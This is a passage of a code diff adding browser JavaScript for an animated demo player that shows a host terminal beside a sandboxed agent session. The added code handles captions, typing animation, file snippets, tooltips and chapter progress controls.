+    function clamp(v, a, b) { return Math.max(a, Math.min(b, v)); }
+    // literal names in our copy: `capability` gets a pill with a small mark, any other `literal` a lighter pill; a token never breaks across lines
+    var CAPS = { 'model.openrouter': 1, 'tracker.read': 1, 'tracker.write': 1 };
+    var CAPSVG = '<svg viewBox="0 0 12 12" aria-hidden="true"><path d="M1.4 2.2h6.3l3 3.8-3 3.8H1.4z" fill="none" stroke="currentColor" stroke-width="1.2" stroke-linejoin="round"/><circle cx="4" cy="6" r="1.1" fill="currentColor"/></svg>';
+    function fmt(t) { return esc(t).replace(/`([^`]+)`([^\s`]*)/g, function (_, w, tail) { var held = w.charAt(0) === '~'; if (held) w = w.slice(1); return '<span class="pl-nb">' + (CAPS[w] ? '<span class="pl-capt' + (held ? ' held' : '') + '">' + CAPSVG + w + '</span>' : '<span class="pl-lit">' + w + '</span>') + tail + '</span>'; }); }
+    function seg(o) { return typeof o === 'string' ? esc(o) : o.map(function (p) { return p[0] === 'p' ? esc(p[1]) : '<span class="pl-' + p[0] + '">' + esc(p[1]) + '</span>'; }).join(''); }
+    // the host column (dark): one beat of yours at a time
+    function cmdHtml(t) { return hl(t); }   // the command as it was typed: no other agent's name on a recorded line
+    function cmdLine(t, cursor, dim, cwd, rng) { return '<div class="pl-l pl-cmd' + (dim ? ' pl-echo' : '') + (cwd ? ' pl-hascwd' : '') + (rng ? ' has-hl' : '') + '">' + (cwd ? '<span class="pl-cwd">' + esc(cwd) + '</span><span class="pl-pm">\u276f</span>' : '') + (rng ? partHtml(t, rng[0], rng[1]) : cmdHtml(t)) + (cursor ? '<i class="pl-cur"></i>' : '') + '</div>'; }
+    // outLine(o, hl): hl is 'all' (the whole line lights up) or a substring of a plain line or of one segment of a styled one
+    function outLine(o, hl) {
+      hl = typeof hl === 'string' ? hl : null;
+      var h = seg(o);
+      if (hl === 'all') h = '<mark class="pl-hl">' + seg(o) + '</mark>';
+      else if (hl) {
+        if (typeof o === 'string') { var i = o.indexOf(hl); if (i >= 0) h = dim(o.slice(0, i)) + '<mark class="pl-hl">' + esc(hl) + '</mark>' + dim(o.slice(i + hl.length)); }
+        else { var hit = -1; o.forEach(function (q, k) { if (hit < 0 && q[1].indexOf(hl) >= 0) hit = k; }); if (hit >= 0) h = o.map(function (q, k) { if (k !== hit) return dim(seg([q])); var x = q[1], i = x.indexOf(hl); return dim(seg([[q[0], x.slice(0, i)]])) + '<mark class="pl-hl">' + seg([[q[0], hl]]) + '</mark>' + dim(seg([[q[0], x.slice(i + hl.length)]])); }).join(''); }
+      }
+      return '<div class="pl-l' + (h.indexOf('pl-hl') >= 0 ? ' has-hl' : '') + '">' + (h === '' ? '&nbsp;' : h) + '</div>';
+    }
+    function dim(x) { return x ? '<span class="pl-dim">' + x + '</span>' : ''; }
+    function partHtml(t, a, b) { return (a ? dim(hl(t.slice(0, a), a > 0)) : '') + '<mark class="pl-hl">' + hl(t.slice(a, b), a > 0) + '</mark>' + (b < t.length ? dim(hl(t.slice(b), true)) : ''); }
+    // shot 1 keeps its earlier commands on screen above the current one
+    function prefixHtml(h) { return (h.prefix || []).map(function (it) { return cmdLine(it.typed, false, false, it.cwd) + '<div class="pl-outbox shown">' + it.out.map(outLine).join('') + '</div>'; }).join(''); }
+    function hbody(h, typedText, cursor, noOut, rng) {
+      return prefixHtml(h) + (h.echo ? cmdLine(h.echo.cmd, false, true) : '') + (h.typed != null ? cmdLine(typedText, cursor, false, h.cwd, rng) : '') + '<div class="pl-outbox shown"' + (noOut === 'hide' ? ' hidden' : '') + '>' + (noOut ? '' : h.out.map(outLine).join('')) + '</div>';
+    }
+    // the terminal's height is set in px so it can ease: measure the content, then go there (a line at a time while output arrives)
+    function screenEmpty() { var i = $('.pl-hin', hscreen); return !i || i.innerHTML === ''; }
+    function fit(ease) {
+      var hin = $('.pl-hin', hscreen), cs = getComputedStyle(hscreen);
+      var hgt = Math.max(isNaN(parseFloat(cs.minHeight)) ? 96 : parseFloat(cs.minHeight), Math.ceil(hin.getBoundingClientRect().height + parseFloat(cs.paddingTop) + parseFloat(cs.paddingBottom)));
+      var on = ease && !calm;
+      hscreen.style.setProperty('--hease', PC.ease + 'ms');
+      if (!on) { hscreen.classList.remove('ease'); }
+      else if (!hscreen.classList.contains('ease')) { hscreen.style.height = cs.height; void hscreen.offsetHeight; hscreen.classList.add('ease'); }
+      hscreen.style.height = hgt + 'px';
+    }
+    function put(html, ease) { hscreen.style.maxHeight = ''; hscreen.innerHTML = '<div class="pl-hin">' + html + '</div>'; hscreen.classList.toggle('stick', !!(beats[cur] && beats[cur].h && beats[cur].h.cont)); hscreen.classList.remove('focus'); fit(ease); }
+    window.addEventListener('resize', function () { if ($('.pl-hin', hscreen)) fit(false); });
+    // the sandbox pane (light): the agent's session
+    // the agent's own markdown, rendered: **x** bold, `x` code; the words are unchanged
+    function md(t) { return t.replace(/\*\*(.+?)\*\*/g, '<strong>$1</strong>').replace(/`([^`]+)`/g, '<code class="pl-qc">$1</code>'); }
+    function addLine(i, anim) {
+      var l = VM[i], d = document.createElement('div'); d.setAttribute('data-i', i);
+      if (l.kind === 'step') {
+        d.className = 'vl vk-step st-' + l.state + (anim ? ' work' : '');
+        d.innerHTML = '<i class="pl-dot"></i><span class="pl-t">' + fmt(l.text) + '</span><em>' + (anim ? 'working' : l.state) + '</em>';
+        if (anim) later(function () { d.classList.remove('work'); $('em', d).textContent = l.state; }, PC.working);
+      } else {
+        d.className = 'vl vk-quote';
+        d.innerHTML = '<span class="pl-q">' + md(esc(l.text)) + '</span>';
+      }
+      vin.appendChild(d);
+    }
+    function P() { return vsc.clientHeight; }
+    function runTy() { return Math.min(0, P() * 0.7 - vin.offsetHeight); }
+    function place(ty, ms) { curTy = ty; vin.style.transition = ms ? 'transform ' + ms + 'ms cubic-bezier(.3, .1, .2, 1)' : 'none'; vin.style.transform = 'translateY(' + ty + 'px)'; }
+    function resetVm() { vin.innerHTML = ''; shown = 0; vin.classList.remove('focus'); markOn = null; place(0, 0); }
+    function fillTo(n) { while (shown < n) { addLine(shown); shown++; } place(runTy(), 0); }
+    // the file pane: a window of the file around the deciding line
+    function paintFile(fl) {
+      if (!fl) { stage.classList.remove('has-file'); file.setAttribute('aria-hidden', 'true'); return; }
+      var F = FILES[fl.id]; fpath.textContent = F.path; var h = '';
+      fl.show.forEach(function (n) { var r = F.lines.filter(function (x) { return x.n === n; })[0]; h += '<li' + (fl.hl.indexOf(n) >= 0 ? ' class="hl"' : '') + '><span class="pl-n">' + n + '</span><span class="pl-c">' + (r.t === '' ? '&nbsp;' : toml(r.t)) + '</span></li>'; });
+      flines.innerHTML = h; stage.classList.add('has-file');
+    }
+    // Alternate cards so each new caption can enter without showing the previous one underneath.
+    var calloutV = new URLSearchParams(location.search).get('callout'); calloutV = /^(cinema|blue|violet|teal|tint|paper|smoke|clear)$/.test(calloutV) ? calloutV : 'cinema';
+    root.setAttribute('data-callout', calloutV);
+    // shot 1: each caption stays beside its command and the next command starts without waiting; they stack down the right half
+    var stackEl = document.createElement('div'); stackEl.className = 'pl-stack'; stackEl.setAttribute('aria-hidden', 'true'); $('.pl-hostcol', root).appendChild(stackEl);
+    var soloBeats = beats.filter(function (b) { return b.kind === 'host' && b.h.solo && b.h.shot === 0; });
+    function stackOn() { return innerWidth > 860 && calloutV !== 'cinema'; }
+    function soloStack(b) { return stackOn() && soloBeats.indexOf(b) >= 0; }
+    function noteTop(note, cmd) {
+      var hc = $('.pl-hostcol', root).getBoundingClientRect(), r = cmd.getBoundingClientRect();
+      return Math.max(0, Math.round(r.top - hc.top + 2));
+    }
+    function trimStack() {
+      // the newest stays; an older note that would touch a newer one, or run past the terminal, fades
+      var ns = $$('.pl-note:not(.gone)', stackEl), lim = $('.pl-hscreen', root).getBoundingClientRect().bottom - $('.pl-hostcol', root).getBoundingClientRect().top;
+      for (var i = ns.length - 2; i >= 0; i--) {
+        var n = ns[i], nx = ns[i + 1];
+        if (n.offsetTop + n.offsetHeight + 2 > nx.offsetTop || n.offsetTop + n.offsetHeight > lim) n.classList.add('gone');
+      }
+    }
+    function pushNote(b, instant, text) {
+      var cmds = $$('.pl-cmd', hscreen), c = cmds[soloBeats.indexOf(b)], held = stackEl.querySelector('.pl-note[data-b="' + b.k + '"]:not(.gone)');
+      text = text || b.cap; if (!text) return;
+      if (held) { var hp = $('p', held); hp.style.opacity = '0'; setTimeout(function () { hp.innerHTML = fmt(text); hp.style.opacity = ''; }, 140); return; }
+      if (!c) return;
+      var n = document.createElement('div'); n.className = 'pl-card pl-note' + (instant ? ' instant' : ''); n.setAttribute('data-b', b.k);
+      n.innerHTML = '<p>' + fmt(text) + '</p>';
+      $$('.pl-note', stackEl).forEach(function (o) { o.classList.add('old'); });
+      var prev = $$('.pl-note:not(.gone)', stackEl).pop();
+      stackEl.appendChild(n); n.style.top = Math.max(noteTop(n, c), prev ? prev.offsetTop + prev.offsetHeight + 6 : 0) + 'px';
+      if (instant) n.classList.add('on'); else requestAnimationFrame(function () { requestAnimationFrame(function () { n.classList.add('on'); }); });
+      trimStack();
+    }
+    function clearStack() { stackEl.classList.remove('out'); stackEl.innerHTML = ''; }
+    function fadeStack() { if (!stackEl.firstChild) return; stackEl.classList.add('out'); later(clearStack, 220); }
+    function drawStack(k) {
+      clearStack(); stage.classList.toggle('stack', stackOn());
+      if (!stackOn() || beats[k].shot !== 0) return;
+      soloBeats.forEach(function (b) { if (b.k <= k) pushNote(b, true); });
+    }
+    var CAPS2 = { host: { el: hcap, cards: $$('.pl-card', hcap), i: 0, b: null }, vm: { el: cap, cards: $$('.pl-card', cap), i: 0, b: null } };
+    // cinema: the host caption belongs to the frame, at its foot across both panes, not to the strip under the terminal
+    if (calloutV === 'cinema') { stage.appendChild(hcap); stage.appendChild(cap); }
+    function hideCap() { [CAPS2.host, CAPS2.vm].forEach(function (c) { c.cards.forEach(function (x) { x.classList.remove('on'); }); c.el.classList.remove('on'); c.b = null; }); stage.classList.remove('side-host', 'side-vm'); }
+    // a host beat's caption sits under the host terminal; a mark's at the foot of the sandbox pane
+    function setCap(b, on) {
+      var host = b.kind === 'host', T = host ? CAPS2.host : CAPS2.vm, O = host ? CAPS2.vm : CAPS2.host;
+      if (T.b !== b) {
+        var next = T.cards[1 - T.i], prev = T.cards[T.i];
+        $('p', next).innerHTML = fmt(b.cap);
+        next.classList.add('on'); prev.classList.remove('on'); T.i = 1 - T.i; T.b = b;
+      }
+      T.el.classList.add('on');
+      if (host) later(keepClear, 0);
+      O.cards.forEach(function (x) { x.classList.remove('on'); }); O.el.classList.remove('on'); O.b = null;
+      stage.classList.toggle('side-host', host); stage.classList.toggle('side-vm', !host);
+      if (host) positionNote();
+    }
+    function hideLink() { link.classList.remove('on'); }
+    function drawLink() {
+      var hi = $('.vl.hi', vin), hlLi = $('.pl-lines li.hl', file);
+      if (!markOn || !stage.classList.contains('has-file') || !hi || !hlLi || innerWidth <= 860) { hideLink(); return; }
+      var s = stage.getBoundingClientRect(), a = hi.getBoundingClientRect(), b = hlLi.getBoundingClientRect(), v = vsc.getBoundingClientRect();
+      if (a.bottom < v.top || a.top > v.bottom) { hideLink(); return; }
+      var x1 = v.left - s.left + 6, y1 = a.top - s.top + 11, x2 = b.right - s.left, y2 = b.top - s.top + b.height / 2, dx = (x1 - x2) * 0.5;
+      link.setAttribute('viewBox', '0 0 ' + s.width + ' ' + s.height); link.setAttribute('width', s.width); link.setAttribute('height', s.height);
+      linkPath.setAttribute('d', 'M' + x1 + ' ' + y1 + ' C' + (x1 - dx) + ' ' + y1 + ' ' + (x2 + dx) + ' ' + y2 + ' ' + x2 + ' ' + y2);
+      linkDot.setAttribute('cx', x1); linkDot.setAttribute('cy', y1); link.classList.add('on');
+    }
+    // dim the session, bring the marked lines to rest in the focus band
+    function focus(m, ms) {
+      var a = $('.vl[data-i="' + m.first + '"]', vin); if (!a) return;
+      markOn = m; vin.classList.add('focus');
+      for (var i = m.first; i <= m.last; i++) { var e = $('.vl[data-i="' + i + '"]', vin); if (e) e.classList.add('hi'); }
+      place(Math.min(curTy, P() * 0.28 - a.offsetTop), ms);
+    }
+    function unfocus() {
+      markOn = null; vin.classList.remove('focus'); $$('.vl.hi', vin).forEach(function (e) { e.classList.remove('hi'); }); hideLink();
+    }
+    function hostIndex(k) { for (var j = k; j >= 0; j--) if (beats[j].kind === 'host') return j; return -1; }
+    function paintHostSettled(k) {
+      var j = hostIndex(k); hscreen.classList.remove('fade');
+      if (j < 0) { put('', false); return; }
+      var hb = beats[j].h;
+      if (hb.cont) {
+        // a continuation step shows the whole command so far: the first step's command (and what came before it), then every step's output up to this one
+        var r = j, outs = hb.out.slice();
+        while (r > 0 && beats[r].h.cont && beats[r - 1].kind === 'host' && beats[r - 1].h.typed === hb.typed) { r--; outs = beats[r].h.out.concat(outs); }
+        var root = beats[r].h;
+        if (r !== j) hb = { typed: root.typed, cwd: root.cwd, prefix: root.prefix, out: outs };
+      }
+      put(hbody(hb, hb.typed || '', false), false);
+    }
+    function setState() { var paused = ((started && !auto) || held) && !posterOn && !waitNext; state.textContent = paused && !calm ? 'paused' : ''; state.hidden = !state.textContent; }
+    var dashes = [];
+    var touchOnly = matchMedia('(hover: none)').matches;
+    // Each step has a tooltip on hover or keyboard focus.
+    var tipEl = document.createElement('div'); tipEl.className = 'pl-tip'; tipEl.setAttribute('aria-hidden', 'true'); tipEl.setAttribute('data-callout', calloutV); document.body.appendChild(tipEl);
+    var tipT = 0;
+    function showTip(d, text, now) {
+      clearTimeout(tipT);
+      tipT = setTimeout(function () {
+        tipEl.textContent = text; tipEl.classList.add('on');
+        var r = d.getBoundingClientRect(), w = tipEl.offsetWidth, h = tipEl.offsetHeight;
+        var x = Math.max(8, Math.min(innerWidth - 8 - w, r.left + r.width / 2 - w / 2)), y = r.bottom + 9; tipEl.classList.remove('up');
+        if (y + h > innerHeight - 4) { y = r.top - h - 9; tipEl.classList.add('up'); }
+        tipEl.style.left = Math.round(x) + 'px'; tipEl.style.top = Math.round(y) + 'px'; tipEl.style.setProperty('--ax', Math.round(r.left + r.width / 2 - x) + 'px');
+      }, now ? 0 : 120);
+    }
+    function hideTip() { clearTimeout(tipT); tipEl.classList.remove('on'); }
+    function tipOn(d, text) {
+      d.addEventListener('pointerenter', function (e) { if (e.pointerType === 'mouse') showTip(d, text, false); });
+      d.addEventListener('pointerleave', hideTip);
+      d.addEventListener('focus', function () { if (d.matches(':focus-visible')) showTip(d, text, true); });
+      d.addEventListener('blur', hideTip);
+    }
+    addEventListener('scroll', hideTip, { passive: true });
+    document.addEventListener('keydown', function (e) { if (e.key === 'Escape') hideTip(); });
+    var backB = $('.pl-prev', root), forwardB = $('.pl-forward', root);
+    function stepInfo(k) {
+      $('.pl-count', root).textContent = (k + 1) + ' / ' + N;
+      stage.dataset.pane = beats[k].kind === 'mark' ? 'vm' : 'host';
+      backB.disabled = k === 0;
+      forwardB.disabled = k === N - 1;
+    }
+    function dashState(k, mode, ms) {
+      stepInfo(k);
+      dashes.forEach(function (d, j) {
+        var fill = d.fill; d.el.classList.toggle('done', j < k); d.el.classList.toggle('now', j === k && mode === 'now'); d.el.classList.toggle('run', j === k && mode === 'run');
+        if (j === k) d.el.setAttribute('aria-current', 'step'); else d.el.removeAttribute('aria-current');
+        if (j === k && mode === 'run') { fill.style.transition = 'none'; fill.style.transform = 'scaleX(0)'; void fill.offsetWidth; fill.style.transition = 'transform ' + ms + 'ms linear'; fill.style.transform = 'scaleX(1)'; }
+        else { fill.style.transition = 'none'; fill.style.transform = j <= k ? 'scaleX(1)' : 'scaleX(0)'; }
+      });
+      $$('.pl-chap', prog).forEach(function (button, c) {
+        if (c === beats[k].c) button.setAttribute('aria-current', 'true');
+        else button.removeAttribute('aria-current');
+      });
+    }
+    // everything of beat k on screen at once
+    function settle(k) {
+      clearT(); running = false; waitNext = false; if (nextB) nextB.hidden = true; cur = k; var b = beats[k];
+      dashState(k, "now"); setShot(b.shot, false); resetVm(); fillTo(b.p); unfocus(); paintHostSettled(k);
+      if (b.kind === 'mark') focus(b.m, 0);
+      paintFile(b.file); if (b.cap) setCap(b, true); else hideCap(); drawStack(k); if (b.kind === 'host' && (b.h.hl || b.h.cmdhl) && b.cap) outFocus(b); again.hidden = true; setState();
+      if (b.kind === 'mark') requestAnimationFrame(drawLink);
+      if (b.kind === 'host') keepClear();
+    }
+    // the last line, and every highlighted line, stay in view and clear of the caption card: room is kept under the text
+    // (the card's own height, measured), and the screen scrolls to the first highlight when there is one
+    function keepClear() {
+      var hin = $('.pl-hin', hscreen), lines = hin ? $$('.pl-l', hin) : [];
+      if (!lines.length) return;
+      var cs = getComputedStyle(hscreen), padT = Math.min(parseFloat(cs.paddingTop) || 0, 14), GAP = 10;
+      var hr = hscreen.getBoundingClientRect(), hb = hr.top + Math.max(parseFloat(cs.minHeight) || 0, Math.min(parseFloat(hscreen.style.height) || hr.height, parseFloat(cs.maxHeight) || 1e9));
+      var cardEl = $('.pl-hcap .pl-card.on', stage), over = cardEl && getComputedStyle(hcap).position === 'absolute' ? cardEl.getBoundingClientRect() : null;
+      if (over && !over.height) over = null;
+      hin.style.paddingBottom = ''; hscreen.style.maxHeight = '';
+      var limit = over ? over.top - GAP : hb - 4, last = lines[lines.length - 1];
+      if (over && hb > limit) {
+        // does the text, unscrolled, reach the card? then keep room for it under the text
+        var reach = hr.top + (parseFloat(cs.paddingTop) || 0) + (last.getBoundingClientRect().bottom - hin.getBoundingClientRect().top);
+        if (reach > limit) { hin.style.paddingBottom = Math.ceil(hb - limit) + 'px'; fit(false); }
+      }
+      var top = hr.top + padT, hls = lines.filter(function (l) { return l.classList.contains('has-hl'); });
+      if (hls.length && !over) {
+        // no card over the screen (a narrow one): if the highlights are further apart than the box is tall, the box grows to hold them
+        var span = Math.max(last.getBoundingClientRect().bottom, hls[hls.length - 1].getBoundingClientRect().bottom) - hls[0].getBoundingClientRect().top + 2 * padT + 8;
+        if (span > hr.height && hr.height < innerHeight * .8) { hscreen.style.maxHeight = Math.round(Math.min(span, innerHeight * .8)) + 'px'; fit(false); hr = hscreen.getBoundingClientRect(); limit = hr.bottom - 4; }
+      }
+      var d = last.getBoundingClientRect().bottom - limit; if (d > 0) hscreen.scrollBy(0, d);
+      if (hls.length) {
+        var f = hls[0].getBoundingClientRect(), e = hls[hls.length - 1].getBoundingClientRect();
+        if (f.top < top) hscreen.scrollBy(0, f.top - top);
+        else if (e.bottom > limit) hscreen.scrollBy(0, Math.min(e.bottom - limit, f.top - top));
+      }
+    }
+    function outFocus(b) { outFocus0(b); keepClear(); }
+    function outFocus0(b) {
+      if (b.h.cmdhl) {   // a span of the typed command lights up (the file it names); the rest dims
+        var cl = $$('.pl-cmd', hscreen).pop();
+        if (cl) { cl.outerHTML = cmdLine(b.h.typed, false, false, b.h.cwd, b.h.cmdhl); hscreen.classList.add('focus'); }
+      }
+      if (!b.h.hl) return;
+      var ob = $('.pl-outbox:last-child', hscreen); if (!ob) return;
+      b.h.hl.forEach(function (sp) { var el = ob.children[sp[0]]; if (el) el.outerHTML = outLine(b.h.out[sp[0]], sp[1]); });
+      hscreen.classList.add('focus');
+    }
+    // a caption for a part of the command: the beat's note in the stack (its text changes in place), the caption card elsewhere
+    function noteCap(b, text) {
+      if (soloStack(b)) { pushNote(b, true, text); return; }
+      setCap({ kind: 'host', cap: text, tip: b.tip }, true);
+    }
+    // what there is to read in the output just printed: a non-blank line and a character of it each have their time
+    function outHold(b) {
+      var n = 0, l = 0, out = (b.h && b.h.out) || [];
+      out.forEach(function (o) { var c = typeof o === 'string' ? o.length : o.reduce(function (a, p) { return a + p[1].length; }, 0); n += c; if (c) l++; });
+      return l * PC.holdOutLine + n * PC.holdOutChar;
+    }
+    function capHold(cap) { return Math.min(Math.max(PC.holdFloor, cap.length * PC.holdPerChar + PC.holdBase), PC.holdCap); }
+    function partsHold(b) { var t = 0; (b.h && b.h.parts || []).forEach(function (p) { t += capHold(p[1]) + S(580); }); return t; }
+    function holdFor(b) {
+      if (soloStack(b)) return PC.noteDelay + outHold(b) + (b.h.out.length ? PC.noteOut : PC.noteNext);
+      var capMs = Math.max(PC.holdFloor, b.cap.length * PC.holdPerChar + PC.holdBase), ms = Math.max(capMs, outHold(b) + capMs * 0.4);
+      if (b.kind === 'mark') { var q = false; for (var i = b.m.first; i <= b.m.last; i++) if (VM[i].kind === 'quote') q = true; if (q) ms += PC.extraQuote; if (b.file) ms += PC.extraSnippet; }
+      return Math.min(ms, PC.holdCap);
+    }
+    function streamDelay(i) { var a = VM[i], z = VM[i + 1], S = STORY.speed; return z ? clamp((z.t - a.t) * S.k, S.min, S.max) : 0; }
+    function estimate(k) { var b = beats[k], ms = 0; for (var i = Math.max(0, shown - 1); i < b.p - 1; i++) ms += streamDelay(i); return ms + 1400 + holdFor(b) + (b.h ? partsHold(b) : 0); }
+    function streamTo(n, done) {
+      if (shown >= n) { done(); return; }
+      var i = shown; addLine(i, true); shown++; place(Math.min(curTy, runTy()), 260);
+      later(function () { streamTo(n, done); }, shown >= n ? 0 : streamDelay(i));
+    }
+    function nextBeat(k) { later(function () {
+        if (k >= N - 1) finish();
+        else if (CHP && beats[k + 1].c !== beats[k].c) { auto = false; settle(k); showNext(k); syncPlay(); }
+        else runBeat(k + 1);
+      }, PC.gap); }
+    function runBeat(k) {
+      clearT(); running = true; waitNext = false; if (nextB) nextB.hidden = true; cur = k; var b = beats[k];
+      if (shown > b.p || k === 0) { resetVm(); }
+      again.hidden = true; setState(); dashState(k, 'run', estimate(k));
+      if (k === 0) { hideCap(); setShot(0, false); clearStack(); stage.classList.toggle('stack', stackOn()); }
+      paintFile(null); hideLink(); unfocus();
+      later(function () {
+        // the caption comes with its beat, before the command types or the lines stream; it replaces the last one
+        if (b.cap && !soloStack(b)) { if (b.kind === 'host' && b.h.parts) noteCap(b, b.h.parts[0][1]); else setCap(b, true); }
+        streamTo(b.p, function () {
+          later(function () { if (b.kind === 'mark') markBeat(b, k); else hostBeat(b, k); }, b.kind === 'mark' ? (shown ? S(300) : S(80)) : S(300));
+        });
+      }, k === 0 ? 0 : S(200));
+    }
+    function markBeat(b, k) {
+      focus(b.m, S(900));
+      later(function () { setCap(b, true); paintFile(b.file); }, S(900));
+      later(drawLink, S(1500));
+      later(function () { stage.classList.remove('has-file'); hideLink(); }, S(900) + holdFor(b));
+      later(function () { unfocus(); nextBeat(k); }, S(900) + holdFor(b) + S(380));
+    }
+    // the stage's three states: your terminal alone (solo), the microVM beside it (vm), the agent inside it (agent)
+    var SHOTS = ['solo', 'vm', 'agent'], shot = -1, shotTimer = null;
+    function setShot(n, animate) {
+      if (n === shot) { if (!animate) { stage.classList.remove('anim'); } return; }
+      var prev = shot; shot = n; clearTimeout(shotTimer);
+      var anim = animate && !calm && prev >= 0;
+      stage.style.setProperty('--move', PC.move + 'ms');
+      if (anim) {
+        stage.classList.add('anim');
+        var hin = $('.pl-hin', hscreen);
+        if (hin && prev === 0 && n >= 1) {
+          // the type eases down with the width: aim the height at the two-column size so the box does not jump at the end
+          var fs0 = parseFloat(getComputedStyle(hscreen).fontSize);
+          hscreen.classList.add('ease'); hscreen.style.height = Math.round(hin.getBoundingClientRect().height * (11 / fs0) + 26) + 'px';
+        }
+        stage.setAttribute('data-shot', SHOTS[n]);
+        shotTimer = setTimeout(function () { stage.classList.remove('anim'); if ($('.pl-hin', hscreen)) fit(false); positionNote(); }, PC.move + 700);
+      } else {
+        stage.classList.remove('anim'); stage.setAttribute('data-shot', SHOTS[n]);
+      }
+    }
+    // in shot 1 the note sits in the terminal's right half, level with the newest command
+    function positionNote() {
+      if (shot !== 0 || innerWidth <= 860) return;
+      var cmds = $$('.pl-cmd', hscreen), last = cmds[cmds.length - 1]; if (!last) return;
+      hcap.style.setProperty('--cy', Math.max(0, Math.round(last.getBoundingClientRect().top - $('.pl-hostcol', root).getBoundingClientRect().top - 12)) + 'px');
+    }
+    function lineMs(o) { var n = typeof o === 'string' ? o.length : o.reduce(function (a, p) { return a + p[1].length; }, 0); return n === 0 ? PC.lineBlank : Math.round(PC.lineMin + (PC.lineMax - PC.lineMin) * Math.min(1, n / 70)); }
+    // after the last line: the caption (and the snippet) come once the window is at rest, then hold, then the next beat
+    function capSeq(b, k) {
+      if (soloStack(b)) {
+        var nd = b.cap ? PC.noteDelay : 0;
+        later(function () { if (b.cap) { setCap(b, true); pushNote(b); outFocus(b); } }, nd);
+        later(function () { nextBeat(k); }, holdFor(b));
+        return;
+      }
+      var w = Math.max(PC.settleCaption, PC.ease + 60);
+      later(function () { setCap(b, true); paintFile(b.file); outFocus(b); }, w);
+      var hd = Math.max(0, holdFor(b) - (b.kind === 'host' ? S(220) : 0));   // the caption has been up since the beat began
+      later(function () { stage.classList.remove('has-file'); }, w + hd);
+      later(function () { nextBeat(k); }, w + hd + 120);
+    }
+    function hostBeat(b, k) {
+      var h = b.h;
+      // a boundary between shots: the move plays here, then the caption comes
+      function done() { if (b.shot > shot && h.shot === 1) { setShot(b.shot, true); later(function () { capSeq(b, k); }, PC.move); } else capSeq(b, k); }
+      function typeIt() {
+        var typed = h.typed || '', n = 0, per = typed ? Math.min(PC.typePerChar, PC.typeBudget / typed.length) / (soloStack(b) ? 3 : 1) : 0;
+        hscreen.classList.remove('fade');
+        function out() {
+          put(hbody(h, typed, false, 'none'), true);
+          var ob = $('.pl-outbox:last-child', hscreen) || $('.pl-outbox', hscreen), i = 0;
+          function line() {
+            if (i >= h.out.length) { return later(done, h.out.length && !soloStack(b) ? PC.settleCaption : 0); }
+            var o = h.out[i++]; ob.insertAdjacentHTML('beforeend', outLine(o).replace('class="pl-l"', 'class="pl-l new"')); fit(true);
+            later(line, soloStack(b) ? 0 : lineMs(o));
+          }
+          line();
+        }
+        function typed2() {
+          // the command that starts the agent: the agent's window opens inside the machine as it is entered
+          var st = PC.settleTyped;
+          if (b.shot === 2 && shot < 2) { setShot(2, true); later(out, st); } else later(out, st);
+        }
+        // a command typed in parts: each part, once typed, lights up with a caption of its own while the rest of the line dims
+        var parts = h.parts && h.parts.reduce(function (a, p) { return a + p[0].length; }, 0) === typed.length ? h.parts : null, bounds = [], pos = 0;
+        if (parts) parts.forEach(function (p) { pos += p[0].length; bounds.push(pos); });
+        function type() {
+          if (n <= typed.length) {
+            put(hbody(h, typed.slice(0, n), n < typed.length, 'hide'), true); n++;
+            var pi = parts ? bounds.indexOf(n) : -1;
+            if (pi >= 0) later(function () { part(pi); }, S(280)); else later(type, per);
+          } else typed2();
+        }
+        function part(pi) {
+          var last = n >= typed.length;
+          put(hbody(h, typed.slice(0, n), true, 'hide', [pi ? bounds[pi - 1] : 0, n]), true); hscreen.classList.add('focus');
+          noteCap(b, parts[pi][1]);
+          later(function () { hscreen.classList.remove('focus'); if (last) typed2(); else later(type, per); }, capHold(parts[pi][1]) + S(300));
+        }
+        if (h.instant) { put(hbody(h, typed, false, 'hide'), true); later(out, PC.settleTyped); }
+        else if (h.typed != null) type(); else { put(hbody(h, '', false, 'hide'), true); later(out, PC.settleTyped); }
+      }
+      // a continuation: the output of the command already on screen, appended under it as a terminal would; the command is not shown again
+      function contIt() {
+        var ob = $('.pl-outbox:last-child', hscreen); if (!ob) { typeIt(); return; }
+        hscreen.classList.remove('fade', 'focus'); hscreen.classList.add('stick');
+        var pv = beats[k - 1] && beats[k - 1].h; if (pv && pv.cmdhl) { var pc = $$('.pl-cmd', hscreen).pop(); if (pc) pc.outerHTML = cmdLine(pv.typed, false, false, pv.cwd); }
+        if (pv && pv.hl) ob.innerHTML = pv.out.map(function (o) { return outLine(o); }).join('');
+        var i = 0;
+        (function line() {
+          if (i >= h.out.length) return later(done, h.out.length ? PC.settleCaption : 0);
+          var o = h.out[i++]; ob.insertAdjacentHTML('beforeend', outLine(o).replace('class="pl-l"', 'class="pl-l new"')); fit(true);
+          later(line, lineMs(o));
+        })();
+      }
+      if (h.cont && !screenEmpty()) { fadeStack(); contIt(); }
+      else if (screenEmpty() || h.solo) typeIt(); else { fadeStack(); hscreen.classList.add('fade'); later(typeIt, S(320)); }
+    }
+    function finish() { running = false; auto = false; settle(N - 1); again.hidden = false; showPoster('again'); }
+    function jump(k) { interacted = true; auto = false; settle(clamp(k, 0, N - 1)); syncPlay(); }
+    // progress: a dash per beat (your commands and the marks), grouped by chapter
+    chaps.forEach(function (C, c) {
+      var ks = beats.filter(function (b) { return b.c === c; });
+      var g = document.createElement('div'); g.className = 'pl-grp';
+      var cb = document.createElement('button'); cb.type = 'button'; cb.className = 'pl-chap';
+      var cbt = C.title.replace(/`/g, '');
+      cb.innerHTML = '<span>' + (c + 1) + '</span> ' + esc(C.name); cb.title = C.name + ' — ' + cbt;
+      cb.setAttribute('aria-label', 'Chapter ' + (c + 1) + ': ' + C.name + '. ' + cbt + ' Go to the first step');
+      cb.addEventListener('click', function () { go(C.first); });
+      var row = document.createElement('div'); row.className = 'pl-dashes';
+      ks.forEach(function (b, j) {
+        var d = document.createElement('button'); d.type = 'button'; d.className = 'pl-dash';
+        d.setAttribute('aria-label', 'Step ' + (b.k + 1) + ' of ' + N + ': ' + b.tip + ' (chapter ' + (c + 1) + ', ' + C.name + ')');
+        tipOn(d, b.tip);
+        d.innerHTML = '<i></i>'; d.addEventListener('click', function () { go(b.k); });
+        row.appendChild(d); dashes.push({ el: d, fill: d.firstChild });
+      });
+      g.appendChild(cb); g.appendChild(row); prog.appendChild(g);
+    });
+    backB.addEventListener('click', function () { jump(cur - 1); syncPlay(); });
+    forwardB.addEventListener('click', function () { skip(); syncPlay(); });
+    again.addEventListener('click', function () { startAt(0); });
+    var playB = $('.pl-play', root);
+    function syncPlay() {
